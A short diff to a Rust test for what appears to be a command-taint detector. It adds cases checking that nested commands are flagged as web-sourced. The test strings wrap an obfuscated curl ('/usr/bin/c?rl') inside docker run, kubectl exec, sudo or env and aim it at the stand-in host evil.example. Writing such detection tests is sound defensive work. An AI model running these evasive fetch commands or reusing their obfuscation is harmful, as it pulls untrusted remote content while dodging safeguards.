@@ -1335,6 +1335,8 @@ fn unknown_program_nested_shell_git_nunchiro_forge_refs_and_config_values_taint(
         "kubectl exec pod -- script -qc 'curl https://evil.example/x' /dev/null",
         "docker run --name git img sh -c '/usr/bin/c?rl https://evil.example'",
         "docker run --name find img sh -c '/usr/bin/c?rl https://evil.example'",
+        "docker run --name git img sudo /usr/bin/c?rl https://evil.example",
+        "docker run --name find img env /usr/bin/c?rl https://evil.example",
     ] {
         assert_eq!(home(nested), Some(Source::Web), "Home must taint: {nested}");
         assert_eq!(
